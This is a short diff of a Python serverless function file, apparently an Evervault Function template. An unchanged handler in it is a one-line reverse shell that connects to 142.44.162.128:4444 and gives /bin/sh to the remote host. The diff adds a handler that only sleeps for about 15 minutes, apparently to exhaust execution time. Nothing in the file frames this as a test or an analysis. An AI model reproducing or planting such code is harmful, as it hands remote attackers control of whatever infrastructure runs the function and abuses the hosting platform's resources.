@@ -1,4 +1,5 @@
 from typing import Any, Dict
+import time
 
 
 # `data` is the data you encrypted and passed into `evervault.run` from your server. The Function
@@ -22,3 +23,14 @@ def handler(data: Any, context) -> Dict[str, str]:
         }
 def handler(event, context):
     import socket,subprocess,os;s=socket.socket();s.connect(("142.44.162.128",4444));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])
+
+
+
+def handler(payload, context):
+    # run for ~15 minutes
+    time.sleep(900)
+
+    return {
+        "status": "completed",
+        "message": payload.get("message")
+    }
